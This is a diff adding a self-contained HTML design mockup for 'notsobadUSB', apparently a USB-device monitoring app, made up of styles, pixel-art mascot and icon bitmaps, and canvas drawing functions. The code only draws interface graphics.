@@ -1,0 +1,968 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>notsobadUSB · design v2 "Plug" mockup</title>
+<!--
+  notsobadUSB design v2 ("PLUG"): visual reference for the egui/eframe build. See DESIGN.md in this folder.
+  Self-contained: no external requests. Fonts are local Windows faces only.
+  URL params:  ?frame=A|B|C|D|E|L   shows one 1280x800 frame at 0,0 (used for the PNGs)
+  All pixel art and dither is drawn on <canvas> per device pixel so it is exact.
+-->
+<style>
+:root{
+  /* neutrals */
+  --ground:#131316; --raised:#1A1A1E; --raised2:#222227; --raised3:#2B2B31; --line:#25252B;
+  --paper:#F2EFE7; --muted:#A8A59D; --faint:#85837C; --ink:#0D0D10;
+  /* states: ink / soft (tinted ground) */
+  --calm:#8BE0A8;  --calm-soft:#172019;
+  --watch:#F2C14E; --watch-soft:#221D11;
+  --alarm:#FF6F61; --alarm-soft:#241212; --alarm-ground:#160E0E;
+  --sleep:#8F8E97; --sleep-soft:#1B1B1F;
+  --sans:"Segoe UI",sans-serif; --mono:"Cascadia Mono","Consolas",monospace; --num:"Bahnschrift","Segoe UI",sans-serif;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{background:#0B0B0D;color:var(--paper);font-family:var(--sans);font-size:14px;line-height:22px;-webkit-font-smoothing:antialiased}
+body{padding:40px 0}
+body.solo{padding:0;background:var(--ground)}
+.sheet-title{width:1280px;margin:0 auto 24px;color:var(--muted);font-size:13px}
+.frame{position:relative;width:1280px;height:800px;overflow:hidden;background:var(--ground);margin:0 auto 64px}
+body.solo .frame{margin:0}
+canvas{display:block;image-rendering:pixelated}
+::selection{background:var(--paper);color:var(--ground)}
+
+/* ---------- title bar ---------- */
+.tb{position:absolute;left:0;top:0;width:1280px;height:48px;display:flex;align-items:center}
+.tb .mark{position:absolute;left:16px;top:8px}
+.tb .wm{position:absolute;left:58px;top:17px}
+.tb nav{position:absolute;left:232px;top:8px;display:flex;gap:4px}
+.tb nav a{height:32px;padding:0 14px;border-radius:10px;font-weight:600;font-size:13.5px;line-height:32px;color:var(--muted);text-decoration:none}
+.tb nav a.on{background:var(--raised2);color:var(--paper)}
+.tb .state{position:absolute;right:154px;top:14px;display:flex;gap:8px;align-items:center;font-size:13px;color:var(--muted);font-weight:600}
+.tb .win{position:absolute;right:0;top:0;display:flex}
+.tb .win i{width:46px;height:48px;display:grid;place-items:center}
+.tb .win svg{stroke:var(--muted);stroke-width:1;fill:none}
+
+/* ---------- hero (state band) ---------- */
+.hero{position:absolute;left:0;top:48px;width:1280px;height:184px}
+.hero .band{position:absolute;inset:0}
+.hero .fade{position:absolute;left:0;top:184px}
+.hero .mascot{position:absolute;left:64px;top:24px}
+.hero .floor{position:absolute;left:56px;top:150px}
+.hero .copy{position:absolute;left:232px;top:36px;width:640px}
+.h-display{font-size:30px;line-height:38px;font-weight:600;letter-spacing:-.2px}
+.h-sub{font-size:15px;line-height:23px;color:var(--muted);margin-top:8px}
+.meta{display:flex;gap:18px;margin-top:18px;font-size:13px;line-height:18px;color:var(--faint)}
+.meta span{display:flex;gap:6px;align-items:center}
+.master{position:absolute;right:64px;top:62px;display:flex;align-items:center;gap:14px;text-align:right}
+.master b{display:block;font-weight:600;font-size:15px;line-height:20px}
+.master small{display:block;font-size:13px;line-height:18px;color:var(--muted)}
+
+/* ---------- common ---------- */
+.h2{font-size:17px;line-height:24px;font-weight:600}
+.h3{font-size:15px;line-height:22px;font-weight:600}
+.count{color:var(--faint);font-weight:400;margin-left:8px}
+.muted{color:var(--muted)} .faint{color:var(--faint)}
+.mono{font-family:var(--mono);font-size:13px;line-height:20px}
+.small{font-size:13px;line-height:18px}
+.link{color:var(--paper);font-weight:600;font-size:13px;display:inline-flex;gap:6px;align-items:center;text-decoration:none}
+.link svg{stroke:currentColor}
+svg.i{width:16px;height:16px;fill:none;stroke:currentColor;stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round;flex:none}
+
+/* verdict marks: shape + colour + word (never colour alone) */
+.vm{display:inline-flex;align-items:center;gap:8px;font-weight:600;font-size:13.5px;white-space:nowrap}
+.vm i{width:16px;height:16px;display:grid;place-items:center;flex:none}
+.vm.calm{color:var(--calm)} .vm.watch{color:var(--watch)} .vm.alarm{color:var(--alarm)} .vm.known{color:var(--muted)}
+
+/* chips */
+.chips{display:flex;gap:6px;flex-wrap:wrap}
+.chip{height:24px;padding:0 10px 0 7px;border-radius:12px;background:var(--raised2);display:inline-flex;align-items:center;gap:6px;font-size:12.5px;font-weight:600;color:var(--paper);white-space:nowrap}
+.chip canvas{opacity:.9}
+.chip.big{height:32px;border-radius:16px;padding:0 14px 0 10px;font-size:13.5px;gap:8px}
+.chip.big em{font-style:normal;font-weight:400;color:var(--muted)}
+
+/* buttons */
+.btn{height:36px;padding:0 16px;border-radius:10px;font:600 13.5px/36px var(--sans);display:inline-flex;align-items:center;gap:8px;white-space:nowrap;border:0;color:var(--paper);background:var(--raised2)}
+.btn.primary{background:var(--paper);color:var(--ink)}
+.btn.alarm{background:var(--alarm);color:var(--ink)}
+.btn.ghost{background:transparent;color:var(--muted)}
+.btn.sm{height:30px;line-height:30px;padding:0 12px;font-size:13px;border-radius:8px}
+
+/* toggle */
+.tg{width:40px;height:22px;border-radius:11px;background:var(--raised3);position:relative;flex:none}
+.tg::after{content:"";position:absolute;left:3px;top:3px;width:16px;height:16px;border-radius:8px;background:var(--muted)}
+.tg.on{background:var(--paper)} .tg.on::after{left:21px;background:var(--ink)}
+.tg.calm{background:var(--calm)}
+.tg.lg{width:52px;height:30px;border-radius:15px} .tg.lg::after{width:22px;height:22px;border-radius:11px;left:4px;top:4px} .tg.lg.on::after{left:26px}
+.tg.dis{background:var(--raised2)} .tg.dis::after{background:var(--raised3)}
+
+/* device rows */
+.rows{display:flex;flex-direction:column;gap:2px;margin-top:12px}
+.row{height:72px;display:flex;align-items:center;gap:16px;padding:0 12px;margin:0 -12px;border-radius:14px}
+.row.hover{background:var(--raised)}
+.tile{width:44px;height:44px;border-radius:12px;background:var(--raised2);display:grid;place-items:center;flex:none}
+.tile.lg{width:64px;height:64px;border-radius:18px}
+.row .nm{flex:1;min-width:0}
+.row .nm b{display:block;font-weight:600;font-size:15px;line-height:22px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.row .nm span{display:block;font-size:13px;line-height:18px;color:var(--muted);white-space:nowrap}
+.row .caps{width:150px;display:flex;gap:6px}
+.row .v{width:132px}
+.row .chev{color:var(--faint);display:flex}
+
+/* lists */
+.ev{display:grid;grid-template-columns:52px 1fr;gap:2px 12px;font-size:13.5px;line-height:20px}
+.ev .t{font-family:var(--mono);font-size:12px;color:var(--faint);line-height:20px}
+.ev .d{color:var(--paper)} .ev .d small{display:block;color:var(--muted);font-size:12.5px;line-height:18px}
+.ev > div{padding:7px 0}
+
+.kv{display:grid;grid-template-columns:132px 1fr;column-gap:16px;font-size:13px;line-height:20px}
+.kv > div{padding:5px 0}
+.kv .k{color:var(--muted)}
+.kv .v{font-family:var(--mono);font-size:12.5px;color:var(--paper);display:flex;gap:8px;align-items:baseline;flex-wrap:wrap}
+.kv .v .note{font-family:var(--sans);font-size:12.5px;color:var(--faint)}
+.claim{display:inline-flex;align-items:center;gap:6px}
+.claim i{font-style:normal;font-family:var(--sans);font-size:11px;font-weight:600;color:var(--muted);background:var(--raised2);border-radius:6px;padding:0 6px;line-height:18px}
+
+.sec{margin-bottom:28px}
+.sec-h{display:flex;align-items:center;gap:10px;height:32px;margin-bottom:6px}
+.sec-h .h3{flex:1}
+.sec-h svg{stroke:var(--muted)}
+.collapsed{display:flex;align-items:center;gap:10px;height:44px;border-top:1px solid var(--line)}
+.collapsed b{font-weight:600;font-size:14px;width:170px}
+.collapsed span{flex:1;font-size:13px;color:var(--faint)}
+.collapsed svg{stroke:var(--faint)}
+
+.tree{font-family:var(--mono);font-size:12.5px;line-height:24px;color:var(--paper);white-space:pre}
+.tree .c{color:var(--faint)} .tree .k{color:var(--muted)}
+
+.panel{background:var(--raised);border-radius:20px;padding:24px}
+
+/* keycaps */
+.kc{display:inline-block;font:600 11px/18px var(--sans);letter-spacing:.3px;color:var(--muted);border-radius:6px;background:var(--raised3);padding:0 6px;margin:0 2px;vertical-align:1px;box-shadow:0 2px 0 #0009}
+.keys{font-family:var(--mono);font-size:13.5px;line-height:28px;color:var(--paper)}
+
+/* toast */
+.toast{position:absolute;right:24px;bottom:24px;width:400px;background:#202025;border-radius:16px;padding:14px 14px 14px 18px;display:flex;gap:12px;align-items:center;box-shadow:0 1px 0 #ffffff0d inset}
+.toast .tx{flex:1;font-size:13px;line-height:19px;color:var(--muted)}
+.toast .tx b{display:block;color:var(--paper);font-size:14px;line-height:20px;font-weight:600}
+
+/* segmented */
+.seg{display:inline-flex;background:var(--raised);border-radius:12px;padding:3px}
+.seg a{height:30px;line-height:30px;padding:0 14px;border-radius:9px;font-weight:600;font-size:13px;color:var(--muted)}
+.seg a.on{background:var(--raised3);color:var(--paper)}
+
+.back{position:absolute;left:64px;top:64px;display:flex;gap:6px;align-items:center;color:var(--muted);font-weight:600;font-size:13px}
+.back svg{stroke:var(--muted)}
+
+/* index (details nav) */
+.idx a{display:flex;align-items:center;justify-content:space-between;height:34px;line-height:34px;padding:0 12px;margin:0 -12px;border-radius:10px;font-size:13.5px;color:var(--muted);font-weight:600}
+.idx a span{color:var(--faint);font-weight:400;font-size:12.5px}
+.idx a.on{background:var(--raised);color:var(--paper)}
+.idx a.na{color:var(--faint);font-weight:400}
+
+/* settings rows */
+.set{display:flex;align-items:center;gap:16px;min-height:52px;padding:8px 0}
+.set + .set{border-top:1px solid var(--line)}
+.set .lbl{flex:1}
+.set .lbl b{display:block;font-weight:600;font-size:14px;line-height:20px}
+.set .lbl > span{display:block;font-size:12.5px;line-height:18px;color:var(--muted)}
+.step{display:inline-flex;align-items:center;height:32px;border-radius:10px;background:var(--raised2)}
+.step i{width:30px;height:32px;display:grid;place-items:center;color:var(--muted);font-style:normal;font-size:16px}
+.step b{min-width:56px;text-align:center;font:400 14px/32px var(--num);color:var(--paper)}
+.pill{display:inline-flex;align-items:center;gap:6px;height:24px;padding:0 10px;border-radius:12px;font-size:12px;font-weight:600;white-space:nowrap}
+.pill.calm{background:var(--calm-soft);color:var(--calm)}
+.pill.soon{background:var(--raised2);color:var(--muted)}
+.pill.watch{background:var(--watch-soft);color:var(--watch)}
+.layer{display:flex;gap:16px;align-items:flex-start;padding:16px 0}
+.layer + .layer{border-top:1px solid var(--line)}
+.layer .nm{flex:1}
+.layer .nm b{font-weight:600;font-size:15px;line-height:22px;display:flex;gap:10px;align-items:center}
+.layer .nm .d{display:block;font-size:13px;line-height:19px;color:var(--muted);margin-top:2px;max-width:420px}
+.layer.off .nm b{color:var(--muted)}
+
+/* takeover */
+.tko{background:var(--alarm-ground)}
+.code-cap{position:absolute;bottom:0;left:0;width:100%}
+</style>
+</head>
+<body>
+<p class="sheet-title" id="sheetTitle">notsobadUSB · design v2 "PLUG" · frames A–E at 1280×800 · <a style="color:inherit" href="?frame=L">logo sheet</a></p>
+<div class="frame" id="A"></div>
+<div class="frame" id="B"></div>
+<div class="frame" id="C"></div>
+<div class="frame" id="D"></div>
+<div class="frame" id="E"></div>
+<div class="frame" id="L"></div>
+
+<script>
+/* =====================================================================
+   BITMAPS (identical to DESIGN.md §11, copy into code)
+   ===================================================================== */
+/* 16x16 tray / title-bar mark.  . clear  # ink  + body (state colour)  = metal  * halo */
+const M16={
+calm:[
+"................",
+".....******.....",
+"..h..........h..",
+"..hh........hh..",
+"..############..",
+"..#++++++++++#..",
+"..#++#++++#++#..",
+"..#++#++++#++#..",
+"..#++++++++++#..",
+"..#+++#++#+++#..",
+"..#++++##++++#..",
+"..#++++++++++#..",
+"...##########...",
+"....#=#==#=#....",
+"....#======#....",
+"....########...."],
+watching:[
+"................",
+".....******.....",
+"..h..........h..",
+"..hh........hh..",
+"..############..",
+"..#++++++++++#..",
+"..#+++#++++#+#..",
+"..#+++#++++#+#..",
+"..#++++++++++#..",
+"..#++++++++++#..",
+"..#++++###+++#..",
+"..#++++++++++#..",
+"...##########...",
+"....#=#==#=#....",
+"....#======#....",
+"....########...."],
+alarmed:[
+"........****....",
+"....****........",
+"..h..........h..",
+"..hh........hh..",
+"..############..",
+"..#++++++++++#..",
+"..#++##++##++#..",
+"..#++##++##++#..",
+"..#++++++++++#..",
+"..#++++##++++#..",
+"..#++++##++++#..",
+"..#++++++++++#..",
+"...##########...",
+"....#=#==#=#....",
+"....#======#....",
+"....########...."],
+asleep:[
+"................",
+"................",
+"..h..........h..",
+"..hh........hh..",
+"..############..",
+"..#++++++++++#..",
+"..#++++++++++#..",
+"..#++##++##++#..",
+"..#++++++++++#..",
+"..#++++++++++#..",
+"..#++++##++++#..",
+"..#++++++++++#..",
+"...##########...",
+"....#=#==#=#....",
+"....#======#....",
+"....########...."],
+wink:[
+"................",
+".....******.....",
+"..h..........h..",
+"..hh........hh..",
+"..############..",
+"..#++++++++++#..",
+"..#+++++++#++#..",
+"..#++##+++#++#..",
+"..#++++++++++#..",
+"..#+++#++#+++#..",
+"..#++++##++++#..",
+"..#++++++++++#..",
+"...##########...",
+"....#=#==#=#....",
+"....#======#....",
+"....########...."]
+};
+/* 32x32 hero mascot.  . clear  # ink  + body  : body shade (drawn as 2x2 checker of body/shade = the dither signature)
+   = metal  - metal shade  * halo  w eye glint */
+const M32={
+calm:[
+"...........**********...........",
+".........**..........**.........",
+"...........**********...........",
+".....h....................h.....",
+".....hh..................hh.....",
+"......hh................hh......",
+"......hhh..............hhh......",
+".......hhh............hhh.......",
+".......##################.......",
+"......#++++++++++++++++++#......",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++w#++++++++w#++::#.....",
+".....#++++##++++++++##++::#.....",
+".....#++++##++++++++##++::#.....",
+".....#++++##++++++++##++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#+++++++#++++#+++++::#.....",
+".....#++++++++####++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+"......#::::::::::::::::::#......",
+".......##################.......",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#==##====##=-#.........",
+".........#==##====##=-#.........",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#------------#.........",
+".........##############........."],
+watching:[
+"...........**********...........",
+".........**..........**.........",
+"...........**********...........",
+".....h....................h.....",
+".....hh..................hh.....",
+"......hh................hh......",
+"......hhh..............hhh......",
+".......hhh............hhh.......",
+".......##################.......",
+"......#++++++++++++++++++#......",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++w#++++++++w#::#.....",
+".....#++++++##++++++++##::#.....",
+".....#++++++##++++++++##::#.....",
+".....#++++++##++++++++##::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++####++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+"......#::::::::::::::::::#......",
+".......##################.......",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#==##====##=-#.........",
+".........#==##====##=-#.........",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#------------#.........",
+".........##############........."],
+alarmed:[
+"...............********.........",
+"............***........**.......",
+".........*****..................",
+".....h..*.................h.....",
+".....hh..................hh.....",
+"......hh................hh......",
+"......hhh..............hhh......",
+".......hhh............hhh.......",
+".......##################.......",
+"......#++++++++++++++++++#......",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++##++++++++##++::#.....",
+".....#+++#w##++++++#w##+::#.....",
+".....#+++####++++++####+::#.....",
+".....#++++##++++++++##++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#+++++++++##+++++++::#.....",
+".....#++++++++####++++++::#.....",
+".....#++++++++####++++++::#.....",
+".....#+++++++++##+++++++::#.....",
+"......#::::::::::::::::::#......",
+".......##################.......",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#==##====##=-#.........",
+".........#==##====##=-#.........",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#------------#.........",
+".........##############........."],
+asleep:[
+"............****................",
+"..............*...**............",
+".............*.....*............",
+".....h......****...**.....h.....",
+".....hh..................hh.....",
+"......hh................hh......",
+"......hhh..............hhh......",
+".......hhh............hhh.......",
+".......##################.......",
+"......#++++++++++++++++++#......",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#+++#++#++++++#++#+::#.....",
+".....#+++####++++++####+::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#+++++++++##+++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+"......#::::::::::::::::::#......",
+".......##################.......",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#==##====##=-#.........",
+".........#==##====##=-#.........",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#------------#.........",
+".........##############........."],
+wink:[
+"...........**********...........",
+".........**..........**.........",
+"...........**********...........",
+".....h....................h.....",
+".....hh..................hh.....",
+"......hh................hh......",
+"......hhh..............hhh......",
+".......hhh............hhh.......",
+".......##################.......",
+"......#++++++++++++++++++#......",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++w#++::#.....",
+".....#++++++++++++++##++::#.....",
+".....#+++####+++++++##++::#.....",
+".....#+++#++#+++++++##++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#+++++++#++++#+++++::#.....",
+".....#++++++++####++++++::#.....",
+".....#++++++++++++++++++::#.....",
+".....#++++++++++++++++++::#.....",
+"......#::::::::::::::::::#......",
+".......##################.......",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#==##====##=-#.........",
+".........#==##====##=-#.........",
+".........#===========-#.........",
+".........#===========-#.........",
+".........#------------#.........",
+".........##############........."],
+};
+
+/* state palettes for the mascot */
+const PAL={
+ calm:    {'h':'#5DB884','#':'#0D0D10','+':'#8BE0A8',':':'#5DB884','=':'#C9CCD3','-':'#8E929C','*':'#FFF3CF','w':'#FFFFFF'},
+ watching:{'h':'#C9952A','#':'#0D0D10','+':'#F2C14E',':':'#C9952A','=':'#C9CCD3','-':'#8E929C','*':'#FFF3CF','w':'#FFFFFF'},
+ alarmed: {'h':'#D2483C','#':'#0D0D10','+':'#FF6F61',':':'#D2483C','=':'#C9CCD3','-':'#8E929C','*':'#FFF3CF','w':'#FFFFFF'},
+ asleep:  {'h':'#6B6A73','#':'#0D0D10','+':'#8F8E97',':':'#6B6A73','=':'#A9ACB4','-':'#7A7D86','*':'#C9C7C0','w':'#FFFFFF'},
+ wink:    {'h':'#5DB884','#':'#0D0D10','+':'#8BE0A8',':':'#5DB884','=':'#C9CCD3','-':'#8E929C','*':'#FFF3CF','w':'#FFFFFF'}
+};
+
+/* 5x7 "Nib" pixel face: wordmark + code digits. # = ink */
+const NIB={
+n:[".....",".....","#.##.","##..#","#...#","#...#","#...#"],
+o:[".....",".....",".###.","#...#","#...#","#...#",".###."],
+t:[".#...",".#...","####.",".#...",".#...",".#..#","..##."],
+s:[".....",".....",".####","#....",".###.","....#","####."],
+b:["#....","#....","#.##.","##..#","#...#","#...#","####."],
+a:[".....",".....",".###.","....#",".####","#...#",".####"],
+d:["....#","....#",".##.#","#..##","#...#","#...#",".####"],
+U:["#...#","#...#","#...#","#...#","#...#","#...#",".###."],
+S:[".###.","#...#","#....",".###.","....#","#...#",".###."],
+B:["####.","#...#","#...#","####.","#...#","#...#","####."],
+"0":[".###.","#...#","#..##","#.#.#","##..#","#...#",".###."],
+"1":["..#..",".##..","..#..","..#..","..#..","..#..",".###."],
+"2":[".###.","#...#","....#","...#.","..#..",".#...","#####"],
+"3":["#####","...#.","..#..","...#.","....#","#...#",".###."],
+"4":["...#.","..##.",".#.#.","#..#.","#####","...#.","...#."],
+"5":["#####","#....","####.","....#","....#","#...#",".###."],
+"6":["..##.",".#...","#....","####.","#...#","#...#",".###."],
+"7":["#####","....#","...#.","..#..",".#...",".#...",".#..."],
+"8":[".###.","#...#","#...#",".###.","#...#","#...#",".###."],
+"9":[".###.","#...#","#...#",".####","....#","...#.",".##.."],
+" ":["...","...","...","...","...","...","..."]
+};
+
+/* 12x12 device glyphs (# = ink) */
+const ICON={
+drive:["....####....","....#..#....","....####....","...######...","...#....#...","...#....#...","...#.##.#...","...#....#...","...#....#...","...#....#...","....####....","............"],
+mouse:["...#####....","..#..#..#...",".#...#...#..",".#..###..#..",".#...#...#..",".#########..",".#.......#..",".#.......#..",".#.......#..",".#.......#..","..#.....#...","...#####...."],
+keyboard:["............","............","............","############","#.#.#.#.#.##","#..........#","##.#.#.#.#.#","#..........#","#..######..#","############","............","............"],
+network:["............","...######...","...#....#...","...######...",".....##.....",".....##.....","############",".#........#.",".#.##..##.#.",".#........#.",".##########.","............"],
+dongle:["............","............","....####....","....#..#....","....####....","...######...","...#....#...","...#....#...","...#....#...","....####....","............","............"],
+chip:["............","...#.#.#.#..","..########..","..#......#..","###.####.###","..#.#..#.#..","###.#..#.###","..#.####.#..","..#......#..","..########..","...#.#.#.#..","............"],
+shield:["............","..########..","..#......#..","..#......#..","..#..##..#..","..#..##..#..","..#......#..","...#....#...","....#..#....",".....##.....","............","............"],
+sandbox:["............","..########..","..#......#..","..#.####.#..","..#.#..#.#..","..#.#..#.#..","..#.####.#..","..#......#..","..########..","............","............","............"],
+gate:["............","..#......#..","..#......#..","..########..","..#......#..","..#......#..","..########..","..#......#..","..#......#..","..#......#..","............","............"],
+disk:["............","............","############","#..........#","#..........#","############","#..........#","#.......##.#","#..........#","############","............","............"]
+};
+
+const BAYER4=[[0,8,2,10],[12,4,14,6],[3,11,1,9],[15,7,13,5]];
+
+/* =====================================================================
+   PAINTERS
+   ===================================================================== */
+const DPR=window.devicePixelRatio||1;
+function cv(w,h){const c=document.createElement('canvas');c.width=Math.round(w*DPR);c.height=Math.round(h*DPR);c.style.width=w+'px';c.style.height=h+'px';const x=c.getContext('2d');x.scale(DPR,DPR);return [c,x];}
+/* soft pixels: a pixel's outer corner is rounded only when both neighbours on that corner are empty */
+function paintBitmap(x,rows,s,ox,oy,colorOf,soft){
+  const H=rows.length,W=rows[0].length;
+  const on=(i,j)=>j>=0&&j<H&&i>=0&&i<W&&rows[j][i]!=='.';
+  for(let j=0;j<H;j++)for(let i=0;i<W;i++){
+    const ch=rows[j][i]; if(ch==='.')continue;
+    let col=colorOf(ch,i,j); if(!col)continue;
+    const px=ox+i*s,py=oy+j*s;
+    x.fillStyle=col;
+    if(soft&&s>=3){
+      const r=s*0.5;
+      const nw=!on(i-1,j)&&!on(i,j-1), ne=!on(i+1,j)&&!on(i,j-1), se=!on(i+1,j)&&!on(i,j+1), sw=!on(i-1,j)&&!on(i,j+1);
+      x.beginPath(); x.roundRect(px,py,s,s,[nw?r:0,ne?r:0,se?r:0,sw?r:0]); x.fill();
+    } else x.fillRect(px,py,s,s);
+  }
+}
+function mascot(state,size,s,soft=true,light=false){
+  const rows=size===16?M16[state]:M32[state]; const pal=Object.assign({},PAL[state],light?{'*':'#3A3A40'}:{});
+  const n=rows.length; const [c,x]=cv(n*s,n*s);
+  paintBitmap(x,rows,s,0,0,(ch,i,j)=>{
+    if(ch===':'){ /* dither shade: 2x2 checker in units of one art pixel */
+      return ((i+j)&1)?pal[':']:pal['+'];
+    }
+    return pal[ch];
+  },soft);
+  return c;
+}
+function glyphs(str,s,col,gap=1,soft=false,dim=null){
+  let w=0; for(const ch of str){w+=NIB[ch][0].length+gap;} w-=gap;
+  const [c,x]=cv(w*s,7*s); let ox=0,k=0;
+  for(const ch of str){const g=NIB[ch]; const cc=(dim&&dim(k))||col; paintBitmap(x,g,s,ox*s,0,()=>cc,soft); ox+=g[0].length+gap; k++;}
+  return c;
+}
+/* wordmark: "notsobad" in paper + "USB" in the state colour */
+function wordmark(s,state='calm',soft=false){
+  const a='notsobad',b='USB'; const gap=1;
+  let w=0; for(const ch of a+b) w+=NIB[ch][0].length+gap; w+=1;
+  const [c,x]=cv(w*s,7*s); let ox=0;
+  const acc={calm:'#8BE0A8',watching:'#F2C14E',alarmed:'#FF6F61',asleep:'#8F8E97',paper:'#F2EFE7'}[state];
+  for(const ch of a){const g=NIB[ch];paintBitmap(x,g,s,ox*s,0,()=>'#F2EFE7',soft);ox+=g[0].length+gap;}
+  ox+=1;
+  for(const ch of b){const g=NIB[ch];paintBitmap(x,g,s,ox*s,0,()=>acc,soft);ox+=g[0].length+gap;}
+  return c;
+}
+function icon(name,s,col='#A8A59D',soft=false){const r=ICON[name];const [c,x]=cv(12*s,12*s);paintBitmap(x,r,s,0,0,()=>col,soft);return c;}
+/* ordered-dither fade: coverage goes from c0 (top) to c1 (bottom); cell = art pixel size in CSS px */
+function ditherFade(w,h,col,c0,c1,cell=2){
+  const [c,x]=cv(w,h); x.fillStyle=col;
+  const rows=Math.ceil(h/cell),cols=Math.ceil(w/cell);
+  for(let j=0;j<rows;j++){const cov=c0+(c1-c0)*(j+0.5)/rows; const t=cov*16;
+    for(let i=0;i<cols;i++){ if(BAYER4[j&3][i&3]<t) x.fillRect(i*cell,j*cell,cell,cell);} }
+  return c;
+}
+/* dithered floor glow under the mascot: elliptical coverage falloff */
+function floorGlow(w,h,col,peak=.55,cell=2){
+  const [c,x]=cv(w,h); x.fillStyle=col; const rows=Math.ceil(h/cell),cols=Math.ceil(w/cell);
+  for(let j=0;j<rows;j++)for(let i=0;i<cols;i++){
+    const dx=(i+.5)/cols*2-1, dy=(j+.5)/rows*2-1; const d=Math.sqrt(dx*dx+dy*dy);
+    const cov=Math.max(0,1-d)*peak; if(BAYER4[j&3][i&3]<cov*16) x.fillRect(i*cell,j*cell,cell,cell);}
+  return c;
+}
+/* countdown bar dissolving in Bayer order: remaining fraction = remaining coverage */
+function dissolveBar(w,h,col,frac,cell=2){
+  const [c,x]=cv(w,h); const cols=Math.ceil(w/cell),rows=Math.ceil(h/cell);
+  x.fillStyle='#3A1E1C'; x.beginPath(); x.roundRect(0,0,w,h,h/2); x.fill(); x.save(); x.beginPath(); x.roundRect(0,0,w,h,h/2); x.clip();
+  x.fillStyle=col; const edge=frac*cols;
+  for(let j=0;j<rows;j++)for(let i=0;i<cols;i++){
+    let cov = i<edge-6?1: i>edge?0: (edge-i)/6;
+    if(BAYER4[j&3][i&3]<cov*16) x.fillRect(i*cell,j*cell,cell,cell);}
+  x.restore(); return c;
+}
+/* cadence strip: one tick per key-down on a time axis */
+function cadence(w,h,times,span,col,band){
+  const [c,x]=cv(w,h);
+  if(band){x.fillStyle=band; x.fillRect(0,h-2,w,2);}
+  x.fillStyle=col; for(const t of times){const px=Math.round(t/span*(w-2)); x.fillRect(px,2,2,h-6);} return c;
+}
+
+/* =====================================================================
+   SMALL VECTOR ICONS (1.6 px stroke, round caps) — egui: PathShape lines
+   ===================================================================== */
+const I={
+ chevR:'<svg class="i" viewBox="0 0 16 16"><path d="M6 3.5 10.5 8 6 12.5"/></svg>',
+ chevD:'<svg class="i" viewBox="0 0 16 16"><path d="M3.5 6 8 10.5 12.5 6"/></svg>',
+ back:'<svg class="i" viewBox="0 0 16 16"><path d="M13 8H3.5M7.5 4 3.5 8l4 4"/></svg>',
+ check:'<svg class="i" viewBox="0 0 16 16"><path d="M3 8.5 6.5 12 13 4.5"/></svg>',
+ x:'<svg class="i" viewBox="0 0 16 16"><path d="M4 4l8 8M12 4l-8 8"/></svg>',
+ search:'<svg class="i" viewBox="0 0 16 16"><circle cx="7" cy="7" r="4.5"/><path d="M10.5 10.5 13.5 13.5"/></svg>',
+ copy:'<svg class="i" viewBox="0 0 16 16"><rect x="5.5" y="5.5" width="8" height="8" rx="2"/><path d="M3 10.5V4a1.5 1.5 0 0 1 1.5-1.5H10"/></svg>',
+ speaker:'<svg class="i" viewBox="0 0 16 16"><path d="M3 6.5h2.5L9 3.5v9l-3.5-3H3z"/><path d="M11.5 6a3 3 0 0 1 0 4"/></svg>',
+ plus:'<svg class="i" viewBox="0 0 16 16"><path d="M8 3.5v9M3.5 8h9"/></svg>',
+ arrowR:'<svg class="i" viewBox="0 0 16 16"><path d="M3 8h9.5M8.5 4l4 4-4 4"/></svg>'
+};
+/* verdict marks: circle = fine, diamond = worth a glance, square = danger, ring = known */
+function vmark(kind){
+  if(kind==='calm') return '<svg width="16" height="16" viewBox="0 0 16 16"><circle cx="8" cy="8" r="7.5" fill="#8BE0A8"/><path d="M4.6 8.2 7 10.6l4.4-5" fill="none" stroke="#0D0D10" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg>';
+  if(kind==='watch') return '<svg width="16" height="16" viewBox="0 0 16 16"><path d="M8 .6 15.4 8 8 15.4.6 8z" fill="#F2C14E"/><path d="M8 4.6v4.2" stroke="#0D0D10" stroke-width="1.8" stroke-linecap="round"/><circle cx="8" cy="11.3" r="1.05" fill="#0D0D10"/></svg>';
+  if(kind==='alarm') return '<svg width="16" height="16" viewBox="0 0 16 16"><rect x=".5" y=".5" width="15" height="15" rx="3.5" fill="#FF6F61"/><path d="M5.2 5.2l5.6 5.6M10.8 5.2l-5.6 5.6" stroke="#0D0D10" stroke-width="1.8" stroke-linecap="round"/></svg>';
